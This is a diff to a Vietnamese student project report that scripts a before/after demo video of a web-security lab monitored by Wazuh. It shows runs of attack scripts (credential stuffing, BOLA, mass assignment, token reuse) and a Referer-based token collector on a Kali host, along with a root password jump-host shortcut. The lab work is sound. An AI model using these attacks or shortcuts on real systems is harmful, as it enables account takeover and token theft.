@@ -7,7 +7,7 @@
 > Tuần 8 bắt đầu sau tuần 7 (`report-week7.md`). Bản đầu viết ngày 2026-11-28: mới có kế hoạch và kịch bản
 > video demo, chưa có kết quả đo. Minh chứng (ảnh, log, file đo) để ở `reports/Tuan8/`.
 >
-> **Quy ước ngày:** file này ghi ngày để theo dõi tiến độ. **Báo cáo gửi cô (docx/pdf) và video thì không ghi ngày**:
+> **Quy ước ngày:** file này ghi ngày để theo dõi tiến độ. **Báo cáo gửi cô (docx/pdf) thì không ghi ngày** (video thì để ngày được, chốt 2026-12-04):
 > khi chép sang docx, bỏ các mốc ngày trong câu chữ, chỉ giữ thời lượng (giây) và thứ tự sự kiện.
 
 ## 1. Mục tiêu tuần
@@ -156,7 +156,7 @@ mili giây. Vì vậy t0 lấy từ `started_utc` chứ không từ `nginx.json`
 Quay theo hai đợt: **đợt 1 toàn bộ cảnh Before**, rồi đổi cờ một lần, **đợt 2 toàn bộ cảnh After**; khi dựng thì
 ghép lại theo từng KB. Làm vậy chỉ đổi `.env` hai lần thay vì mười lần.
 
-**Kết nối (đều qua jump host BaoTran@100.107.28.55):**
+**Kết nối (đều qua jump host `root@100.107.28.55` — dùng `root` để Thiện chỉ cần gõ mật khẩu):**
 
 - Kali `192.168.2.154`: terminal chạy script tấn công và collector KB3a.
 - mini-shop-vm `192.168.2.181`: SSH kèm `-D 1080` để Chrome trỏ SOCKS `127.0.0.1:1080` mở `https://192.168.50.30`;
@@ -215,8 +215,7 @@ Tổng khoảng 14 phút 45 giây. Nếu cần rút còn 10 phút: bỏ cảnh 2
 - Dashboard Wazuh hiển thị giờ VN còn log active response là UTC: ghi chú "UTC+7" trên màn hình để cô không thấy
   lệch giờ.
 - Che `X-Internal-Key`, nội dung `.env` ngoài khối cờ, và đường dẫn khóa JWT nếu lọt vào khung hình.
-- Video gửi cô không có ngày: không nói ngày, không ghi ngày trên chữ chèn. Log và Dashboard có mốc ngày giờ sẵn,
-  nếu muốn bỏ thì cắt khung chỉ còn phần giờ.
+- Video **được** để ngày (chốt 2026-12-04): không cần cắt mốc ngày giờ trên log hay Dashboard.
 - Không ngồi chờ 15 phút tự gỡ chặn: dùng ảnh T1 đã có (`T1_KB1_after_ar_4_log_add_remove_900s.png`).
 
 ### 4.4. Sau khi quay
@@ -226,6 +225,103 @@ Tổng khoảng 14 phút 45 giây. Nếu cần rút còn 10 phút: bỏ cảnh 2
 - [ ] Phụ đề tiếng Việt cho các câu chính.
 - [ ] Trả lab về snapshot sạch để tiếp tục đo tuần 8.
 - [ ] Ghi link video vào mục 5 của file này.
+
+### 4.5. Hướng dẫn quay chi tiết (thao tác thực tế, 2026-12-04)
+
+Quay **không lời**, lồng tiếng/chú thích sau. Vì không có lời, mỗi cảnh phải có **một dòng chữ trên màn hình** (OBS →
+Text GDI+) để biết đang xem gì, ví dụ `KB1 - Credential stuffing - BEFORE`.
+
+> **QUAN TRỌNG NHẤT — màu nền:** chỉnh PowerShell/CMD (và Windows Terminal) **nền trắng, chữ đen** trước khi quay, chữ
+> cỡ 16-18. Terminal mặc định nền đen rất khó nhìn trên video. Windows Terminal: Settings → Profiles → Defaults →
+> Appearance → Color scheme **One Half Light**, Font size 16-18.
+
+**Nhịp mỗi cảnh:** sửa chữ OBS → `demo_reset` ở tab mini-shop-vm → F9 quay → chạy lệnh → dừng 2-3 giây ở kết quả → F9 dừng.
+
+#### A. Chuẩn bị (một lần)
+
+1. **Snapshot 4 VM** (nếu có quyền), đặt tên `truoc-quay-video`. Không có thì bỏ qua, `demo_reset` đủ để quay lại cảnh.
+2. **Mở SSH (dùng `root` ở jump host để chỉ gõ mật khẩu, không cần key của Thiện):**
+   ```bash
+   # Tab 1 — Kali
+   ssh -J root@100.107.28.55 kali@192.168.2.154
+   # Tab 2 — mini-shop-vm, kèm SOCKS 1080 cho Chrome (KB3a)
+   ssh -J root@100.107.28.55 -D 1080 mini-shop-vm@192.168.2.181
+   # Tab 3 — Wazuh, kèm 8443 cho Dashboard
+   ssh -J root@100.107.28.55 -L 8443:localhost:443 wazuh-user@192.168.2.139
+   # Tab 4 — mini-shop-vm lần nữa (không có -D 1080), để hiện dòng ADD/LOCK:
+   sudo tail -n 0 -f /var/ossec/logs/active-responses.log
+   ```
+   `-n 0` để không in log cũ.
+3. **Kiểm lab:** Kali `curl -k -s -o /dev/null -w "%{http_code}\n" https://192.168.50.30/health` ra `200`;
+   mini-shop-vm `docker ps` thấy 4 container Up và `sudo grep -c internal/lock /var/ossec/active-response/bin/revoke_session.sh` ra `4`.
+4. **Tạo `demo_reset` ở tab 2** (dán khối, gõ `demo_reset` thử ra `reset-xong`):
+   ```bash
+   demo_reset() {
+     echo "" > ~/DoAnCN/deploy/nginx/blocklist.map && docker exec minishop-nginx-1 nginx -s reload
+     docker exec minishop-redis-1 sh -c 'redis-cli --scan --pattern "behavior:*" | xargs -r redis-cli del >/dev/null'
+     ID=$(docker exec minishop-db-1 psql -U minishop -d minishop -t -A -c "select id from users where username='trang'")
+     docker exec minishop-redis-1 redis-cli del user:locked:$ID >/dev/null
+     docker exec minishop-db-1 psql -U minishop -d minishop -c "update users set role='customer' where username='trang'" >/dev/null
+     echo reset-xong
+   }
+   ```
+5. **Dashboard:** `https://localhost:8443` → Threat Hunting → Events, tìm `rule.id: 1002*`, Last 15 minutes, cột
+   `rule.id`, `rule.level`, `rule.description` (bỏ `agent.name` cho gọn). Video để ngày được nên không cần giấu mốc.
+6. **Chrome qua SOCKS (cho KB3a).** Tắt hẳn Chrome trước (`taskkill /F /IM chrome.exe`), rồi PowerShell:
+   ```powershell
+   & "C:\Program Files\Google\Chrome\Application\chrome.exe" --proxy-server="socks5://127.0.0.1:1080" --user-data-dir="$env:TEMP\chrome-demo" https://192.168.50.30
+   ```
+   Lỗi `ERR_CONNECTION_TIMED_OUT` = Chrome không đi qua proxy (còn Chrome khác đang mở, hoặc chép thiếu `--user-data-dir`);
+   kiểm `chrome://net-internals/#proxy` phải thấy `socks5://127.0.0.1:1080`. Tab 2 (có `-D 1080`) phải còn mở.
+7. **OBS:** Video 1920x1080 30 FPS; Output định dạng `mkv` (quay xong Remux → mp4); 1 Scene gồm Display Capture + Text
+   GDI+ (sửa chữ mỗi cảnh); gán hotkey Start/Stop (F9).
+
+#### B. Đợt 1 — BEFORE
+
+Đặt Before ở tab 2 (`nano .env`): `OBJECT_AUTHZ=off PROPERTY_AUTHZ=off TOKEN_ROTATION=off DPOP=off BEHAVIOR_MODULE=off
+TRUST_ANY_XFF=on TOKEN_IN_URL=on`, rồi:
+```bash
+docker compose --env-file .env -f deploy/docker-compose.yml up -d --force-recreate nginx api
+sleep 5 && demo_reset
+```
+
+| Cảnh | Chữ OBS | Lệnh (Kali, trong `~/DoAnCN/attacks`) | Dừng hình ở |
+| --- | --- | --- | --- |
+| 2 cờ | `Trang thai BEFORE` | tab 2: `grep -E "^(OBJECT_AUTHZ\|PROPERTY_AUTHZ\|TOKEN_ROTATION\|DPOP\|BEHAVIOR_MODULE\|TRUST_ANY_XFF\|TOKEN_IN_URL)=" .env` (ĐỪNG `cat .env` — lộ key) | 7 dòng cờ |
+| 3 KB1 | `KB1 Credential stuffing BEFORE` | `python3 kb1_stuffing.py --target https://192.168.50.30 --insecure` | 5 tài khoản bị chiếm; tab log phải trống |
+| 4 KB2 | `KB2 BOLA BEFORE` | `python3 kb2_bola.py --target https://192.168.50.30 --insecure` | `Tìm thấy: 20`, `Invoice lấy được: 20` |
+| 5 KB3a | `KB3a Token lo qua Referer BEFORE` | xem khối riêng bên dưới | collector in token + `GET /api/me -> 200` |
+| 6 KB3b | `KB3b Dung lai refresh token BEFORE` | `python3 kb3b_refresh_reuse.py --target https://192.168.50.30 --insecure` | dùng lại token thành công |
+| 7 KB4 | `KB4 Mass assignment BEFORE` | `python3 kb4_mass_assignment.py --target https://192.168.50.30 --insecure` | role thành `admin`; chờ 2-3 s thấy `LOCK: rule 100261` ở tab log, rồi Dashboard có 100261 |
+
+**KB3a (cả Before và After):**
+1. Tab Kali chạy collector, để chạy suốt cảnh: `python3 kb3a_collector.py --port 8443 --cert ~/kali.crt --key ~/kali.key --target https://192.168.50.30 --insecure`
+2. Chrome (SOCKS) mở `https://192.168.50.10:8443/p.png` một lần, Advanced → Proceed (nhận cert Kali).
+3. Tab Kali khác lấy link nạn nhân:
+   ```bash
+   T=$(curl -sk -X POST https://192.168.50.30/auth/login -H 'Content-Type: application/json' -d '{"username":"trang","password":"123456"}' | python3 -c 'import sys,json;print(json.load(sys.stdin)["access_token"])')
+   echo "https://192.168.50.30/kb3a/?access_token=$T&collector=https://192.168.50.10:8443/p.png"
+   ```
+4. Quay: dán link vào Chrome (trái), collector (phải). Before: collector in Referer có token + replay 200; mở DevTools
+   (F12) → Network → `p.png` cho thấy header `Referer` chứa token. After: collector chỉ thấy origin, không replay.
+
+#### C. Đợt 2 — AFTER
+
+Đổi `.env` sang After (7 cờ đảo lại: 5 cái đầu `on`, `TRUST_ANY_XFF=off`, `TOKEN_IN_URL=off`), chạy lại lệnh
+`docker compose ... up -d --force-recreate nginx api` và `demo_reset`. Lệnh tấn công **giống đợt 1 nhưng thêm `--dpop`**.
+Mỗi cảnh quay thêm tab log active response và Dashboard.
+
+| Cảnh | Chữ OBS | Lệnh (thêm `--dpop`) | Cần thấy |
+| --- | --- | --- | --- |
+| 2 cờ | `Trang thai AFTER` | `grep ...` như trên | 7 dòng cờ đảo lại |
+| 3 KB1 | `KB1 ... AFTER` | `python3 kb1_stuffing.py --target https://192.168.50.30 --insecure --dpop` | chuyển sang 403, `ADD` ở tab log, 100210 trên Dashboard; phần tự gỡ 900 s dùng ảnh `T1_KB1_after_ar_4_log_add_remove_900s.png`, không ngồi chờ |
+| 4 KB2 | `KB2 ... AFTER` | `python3 kb2_bola.py --target https://192.168.50.30 --insecure --dpop` | 404, `LOCK: rule 100220`, chuỗi 401, `Invoice lấy được: 0`. Dashboard có 100220 rồi một loạt 100203 (đăng nhập vào TK đã khóa — đúng hành vi) |
+| 5 KB3a | `KB3a ... AFTER` | collector + Chrome như khối KB3a | collector chỉ thấy origin, không replay. Nói rõ KB3a **cố ý không có cảnh báo** |
+| 6 KB3b | `KB3b ... AFTER` | `python3 kb3b_refresh_reuse.py --target https://192.168.50.30 --insecure --dpop` | 401 (DPoP), nạn nhân giữ phiên; Dashboard có 100231 (level 12) sau ~2-3 s; **không** có dòng active response |
+| 7 KB4 | `KB4 ... AFTER` | `python3 kb4_mass_assignment.py --target https://192.168.50.30 --insecure --dpop` | 422, role vẫn `customer`; Dashboard có 100262 (level 12); không khóa tài khoản |
+
+Trước **mỗi** cảnh After nhớ `demo_reset` (không thì KB1 không bị chặn lại vì cảnh báo chỉ nổ 1 lần/600 s, KB2/KB4 kẹt
+vì `trang` còn bị khóa).
 
 ## 5. Kết quả đã có
 
